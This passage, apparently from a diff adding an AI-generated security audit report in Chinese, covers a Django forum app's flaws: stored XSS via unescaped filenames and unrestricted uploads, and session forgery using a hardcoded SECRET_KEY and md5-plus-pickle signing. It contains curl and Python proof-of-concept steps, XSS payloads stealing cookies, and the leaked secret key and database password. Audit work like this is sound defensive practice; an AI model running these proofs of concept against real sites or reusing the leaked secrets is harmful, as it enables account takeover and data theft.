+curl -s -b c.txt -X POST 'http://<TARGET>/wiki/topic/<TOPIC_ID>/replayAJAX/' \
+  --data-urlencode 'body=[附件:42]'
+
+# 4) 任何人打开该主题页面（或 GET /wiki/ajax/show_posts/<TOPIC_ID>/）时脚本执行
+curl -s 'http://<TARGET>/wiki/ajax/show_posts/<TOPIC_ID>/' | grep 'onerror'
+```
+
+**预期效果**：渲染后的 body_html 中出现 `<a href="/ydata/attachment/42/" target="_blank"><img src=x onerror=alert(document.cookie)></a>`，浏览器加载后弹窗。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review（完整污点链：上传文件名 → Attachment.name → ylinux_text_filter 拼接 → body_html → 模板 |safe）；未执行登录后写操作验证] 已核对 app/ydata/models.py:408（a.name 拼入 <a>）、:426（t.name）、:444（img.name 拼入 <img alt>）三处均未调用 escape；filter 被作为 Markdown myfilter 使用（models.py:198、:260）；输出点 templates/wiki/post.html:12 用 `|safe`。未执行动态验证（需登录上传 + 发帖，属写操作）。</div>
+          <div class="screenshot"><img src="code_evidence/ylinux_text_filter_unescaped.png（无浏览器截图工具；以源码证据代替，建议人工复核）" alt="app/ydata/models.py:408/426/444 未转义的 name 拼接" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: code_evidence/ylinux_text_filter_unescaped.png（无浏览器截图工具；以源码证据代替，建议人工复核）</p>'"><p>app/ydata/models.py:408/426/444 未转义的 name 拼接</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 对拼入 HTML 的所有字段（a.name、t.name、img.name）使用 `django.utils.html.escape()`：`place_html = u'<a href="%s">%s</a>' % (escape(url), escape(obj.name))`；2) 上传时用 `get_valid_filename` 清洗文件名字符集；3) 把 `ylinux_text_filter` 输出的 HTML 再做一次 bleach 白名单清洗；4) 输出层对已清洗结果才用 `|safe`。</div>
+        </div>
+        <div class="card" data-severity="medium" data-category="file_handling" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-013</span>
+            <span class="severity-badge" style="background:#ca8a04">MEDIUM (5.4)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">file_handling</span>
+          </div>
+          <h3>附件上传无扩展名/内容校验，且上传目录经 /ymedia/ 静态服务同源映射 → 上传任意 HTML</h3>
+          <p class="summary">app/ydata/views.py 的 upload_single_file（@login_required）把上传文件名 f.name 直接拼入存储路径 `str(id) + '-' + str(req.user.id) + '-' + f.name` 并写入 MEDIA_ROOT/ydata/attachments/，全程无扩展名白名单、无 content-type/内容校验、无文件名清洗。而 urls.py:59-63 在 DEBUG 下用 django.views.static.serve 把整个 MEDIA_ROOT 映射到 `/ymedia/`，上传的 .html/.svg 会被浏览器以 text/html 同源渲染，构成上传型存储 XSS（并可配合 F-002 的目录列表定位）。同仓库的 AddPostForm.save_attachment（app/ydata/forms.py:57-66）也类似，但那里改用固定 `%d.0` 文件名，风险较低。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 5.4/10.0</strong> <code>CVSS:3.1/AV:N/AC:L/PR:L/UI:R/S:C/C:L/I:L/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>Low — 无需特殊条件即可利用</td></tr><tr><td><b>PR</b></td><td>Low — 需要普通用户权限</td></tr><tr><td><b>UI</b></td><td>Required — 需要受害者主动操作（如点击链接、访问页面）</td></tr><tr><td><b>S</b></td><td>Changed — 漏洞可影响其他组件（如沙箱逃逸）</td></tr><tr><td><b>C</b></td><td>Low — 有限信息泄露</td></tr><tr><td><b>I</b></td><td>Low — 数据可被部分修改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 1) 已登录用户可上传任意扩展名的文件（.html/.svg/.htaccess/.php 等），完全无内容校验；2) 文件落在 MEDIA_ROOT/ydata/attachments/ 下，而 urls.py:61 把整个 MEDIA_ROOT 以 django.views.static.serve 映射到 /ymedia/，因此上传的 .html/.svg 可在站点同源下以 text/html 渲染 → 存储型 XSS（可窃取未设 HttpOnly 的会话）；3) 文件名未做任何字符集清洗（含路径分隔符/引号），拼接路径时可能造成非预期写入（具体是否可穿越取决于 Django 框架对 UploadedFile.name 的清洗）。</div>
+          <div class="detail"><strong>PoC:</strong><pre>**前置条件**：任意已登录（激活）账号；一个可用的 topic id（不存在也能继续，views.py:48-50 会降级为 topic=False）。
+
+```bash
+# 1) 登录
+curl -s -c c.txt -X POST http://<TARGET>/account/login/ \
+     -d 'username=<USER>&password=<PASSWORD>' -o /dev/null
+
+# 2) 上传一个 HTML 文件（扩展名完全无校验）
+cat > /tmp/x.html <<'EOF'
+<script>alert(document.cookie)</script>
+EOF
+curl -s -b c.txt -X POST 'http://<TARGET>/ydata/uploadsf/1/' \
+  -F 'single_file=@/tmp/x.html;filename=x.html'
+
+# 3) 上传后的文件落在 MEDIA_ROOT/ydata/attachments/1-<UID>-x.html
+#    通过 /ymedia/ 静态服务直接访问（同源 text/html）
+curl -s -i 'http://<TARGET>/ymedia/ydata/attachments/1-<UID>-x.html'
+# 预期：HTTP 200，Content-Type: text/html → 浏览器执行 alert
+
+# 4) 目录列表可直接看到已上传文件（若启用 show_indexes）
+curl -s 'http://<TARGET>/ymedia/ydata/'
+```
+
+**本次已执行的关联验证**：http_probe 已确认 `GET /ymedia/` 返回 200 且为 `Index of /` 目录列表（见 F-002），即 MEDIA_ROOT 确实经 static serve 对公网映射；`GET /ymedia/ydata/attachments/` 返回 404 但 Django DEBUG 页直接泄露了服务端绝对路径 `/app/ylinux/ymedia/ydata/attachments`。上传 POST 与后续访问未实际执行（写操作）。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [http_probe（确认 MEDIA_ROOT 经 static serve 公开映射）+ code_review（确认上传无白名单）] http_probe: GET /ymedia/ -> 200，body 为 `<h1>Index of /</h1>` 并列出 themes/、images/、js/、ydata/ 等子目录，证实 MEDIA_ROOT 已映射到 /ymedia/ 且目录列表开放（同 F-002）；GET /ymedia/ydata/attachments/ -> 404 且在 DEBUG 页泄露服务端绝对路径 `/app/ylinux/ymedia/ydata/attachments`（说明该目录在当前实例尚不存在）。app/ydata/views.py:78-84 代码核对确认无任何扩展名/内容校验。因需登录后 POST 上传，未执行写操作动态验证。</div>
+          <div class="screenshot"><img src="code_evidence/upload_no_extension_check.png（无浏览器截图工具；以 http_probe 结果与源码证据代替，建议人工复核）" alt="/ymedia/ 200 目录列表（MEDIA_ROOT 公开）+ app/ydata/views.py:78-84 无扩展名白名单" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: code_evidence/upload_no_extension_check.png（无浏览器截图工具；以 http_probe 结果与源码证据代替，建议人工复核）</p>'"><p>/ymedia/ 200 目录列表（MEDIA_ROOT 公开）+ app/ydata/views.py:78-84 无扩展名白名单</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 上传时做扩展名白名单（如 png/jpg/gif/txt/pdf/zip）与 content-type 校验，并重命名存储文件（使用随机名 + 白名单后缀，不要用用户文件名）；2) 使用 `django.utils.text.get_valid_filename(f.name)` 清洗文件名；3) 将不可信上传文件放在不能执行脚本的域名/路径（如单独的 cookie 隔离域名或设置 `X-Content-Type-Options: nosniff` 与强制 `Content-Disposition: attachment`）；4) 关闭 static serve 的 open 目录（show_indexes=False），生产由 Web 服务器限制目录下脚本执行。</div>
+        </div>
+        <div class="card" data-severity="high" data-category="crypto" data-status="partially_verified">
+          <div class="card-header">
+            <span class="fid">F-014</span>
+            <span class="severity-badge" style="background:#ea580c">HIGH (7.4)</span>
+            <span class="status-badge" style="background:#ca8a04">⚠️ Partial</span>
+            <span class="category-tag">crypto</span>
+          </div>
+          <h3>SECRET_KEY 硬编码在仓库且会话完整性仅用 md5(pickled+KEY) 保护（弱哈希+pickle）</h3>
+          <p class="summary">settings.py 中硬编码了 Django SECRET_KEY（注释里还写着 “don't share it with anybody”），而 app/sessions/models.py 直接用它以 md5(pickled + SECRET_KEY) 的方式做会话数据完整性校验，接着又对同一份数据 pickle.loads。密钥写在源码里意味着：任何能访问代码的人都能计算出合法签名，从而伪造会话数据（包含 _auth_user_id/_auth_user_backend），或直接注入恶意 pickle 对象。此外数据库口令也以 '123456' 硬编码（settings.py:49）。</p>
+          <div class="detail cvss-block"><strong>CVSS 3.1: 7.4/10.0</strong> <code>CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:N</code>
+            <table class="cvss-table"><tr><td><b>AV</b></td><td>Network — 攻击者可通过网络远程利用</td></tr><tr><td><b>AC</b></td><td>High — 需要特定条件或竞争窗口</td></tr><tr><td><b>PR</b></td><td>None — 无需任何身份认证</td></tr><tr><td><b>UI</b></td><td>None — 无需用户参与</td></tr><tr><td><b>S</b></td><td>Unchanged — 漏洞只影响自身组件</td></tr><tr><td><b>C</b></td><td>High — 大量敏感数据泄露</td></tr><tr><td><b>I</b></td><td>High — 数据可被完全篡改</td></tr><tr><td><b>A</b></td><td>None — 不影响可用性</td></tr></table>
+          </div>
+          <div class="detail"><strong>Impact:</strong> 1) SECRET_KEY 硬编码在仓库中，任何能读到源码的人都能用它推导会话完整标签名；2) 会话完整性仅用 md5(pickled + SECRET_KEY)（非 HMAC），且随后 pickle.loads 对同一份数据反序列化，一旦签过校验即可能反序列化利用；3) 签名算法又是弱哈希 md5，若密钥可猜则可离线构造；4) 签名比较未用常量时间对比，可被时序分测（minor）。</div>
+          <div class="detail"><strong>PoC:</strong><pre>**前置条件**：能读到仓库源码（settings.py 中的 SECRET_KEY）；并且服务端会反序列化客户端可控的 session_data（本仓库的 app/sessions/models.py:encode/get_decoded）。
+
+```python
+# 用仓库里公开的 SECRET_KEY 为任意 session 数据生成合法签名（离线）
+import base64, hashlib, pickle
+SECRET_KEY = 'c#0cz^i$lyr6*b*xe-t@0tqc_c3dnju=+c1lk^k7(r^7lhz$g@'
+session = {'_auth_user_id': 1, '_auth_user_backend': 'ylinux.app.account.backends.ModelBackend'}
+pickled = pickle.dumps(session)
+print(base64.encodestring(pickled + hashlib.md5(pickled + SECRET_KEY).hexdigest()))
+
+# 对比：服务端 get_decoded() 用同样的 md5(pickled + SECRET_KEY) 校验，因此上述 blob 必然通过
+```
+
+**预期效果**：签过的 blob 能通过 `get_decoded()` 的散列比较，得到伪造的 session 字典（或直接向 pickle 流注入自定义对象）。
+
+**不确定性（confidence=medium）**：本项目自定义的 sessions 应用把 session 存在数据库表 `ylinux_session` 中，cookie 只携带 session_key，因此直接伪造 cookie 数据不一定可行，需要能写入 session 行或确认 SESSION_ENGINE 选择。SECRET_KEY 硬编码本身是确定的事实。</pre></div>
+          <div class="detail"><strong>Verification:</strong> [code_review（settings.py 与 app/sessions/models.py 核实）+ http_probe 间接核实存储代码在运行（受限于无法直接观察会话反序列化）] 已核对 settings.py:79 硬编码 SECRET_KEY、:49 硬编码 DB 口令 '123456'；app/sessions/models.py:17-19 encode 与 :60-67 get_decoded 使用 `md5_constructor(pickled + settings.SECRET_KEY)` 作为仅有的完整性保护，并接着 `pickle.loads(pickled)`。http_probe 仅能间接说明应用在运行（GET /account/login/ -> 200，会话由 ylinux.app.sessions.middleware.SessionMiddleware 处理），未能构造合法 session 数据做动态验证（需写入 ylinux_session 表）。</div>
+          <div class="screenshot"><img src="code_evidence/secret_key_hardcoded.png（无浏览器截图工具；以源码证据代替，建议人工复核）" alt="settings.py:79 SECRET_KEY 硬编码；app/sessions/models.py:17-19、:60-67 md5 完整性校验 + pickle.loads" onerror="this.parentElement.innerHTML='<p class=missing>📷 Screenshot not found: code_evidence/secret_key_hardcoded.png（无浏览器截图工具；以源码证据代替，建议人工复核）</p>'"><p>settings.py:79 SECRET_KEY 硬编码；app/sessions/models.py:17-19、:60-67 md5 完整性校验 + pickle.loads</p></div>
+          <div class="detail remediation"><strong>Remediation:</strong> 1) 立即轮换 SECRET_KEY，改为从环境变量/密钥管理服务读取；2) 会话完整性改用 `django.utils.crypto.salted_hmac`（HMAC-SHA256）而不是裸 md5(pickled + SECRET_KEY)，并用常量时间对比；3) 不要用 pickle 序列化会话数据，改用 JSON 彻底消除反序列化 RCE；4) 数据库口令 '123456'（settings.py:49）同样应从源码移除并改为强口令。</div>
+        </div>
+  </div>
+</div>
+
+<script>
+function filterCards(filter) {
+  document.querySelectorAll('.filter-btn').forEach(b => b.classList.remove('active'));
+  event.target.classList.add('active');
+  document.querySelectorAll('.card').forEach(card => {
+    if (filter === 'all') { card.classList.remove('hidden'); return; }
+    const sev = card.dataset.severity;
+    const status = card.dataset.status;
+    if (filter === 'verified') { card.classList.toggle('hidden', status !== 'verified'); }
+    else if (filter === 'not_executed') { card.classList.toggle('hidden', status !== 'not_executed' && status !== 'unknown'); }
+    else { card.classList.toggle('hidden', sev !== filter); }
+  });
+}
+</script>
+</body>
+</html>
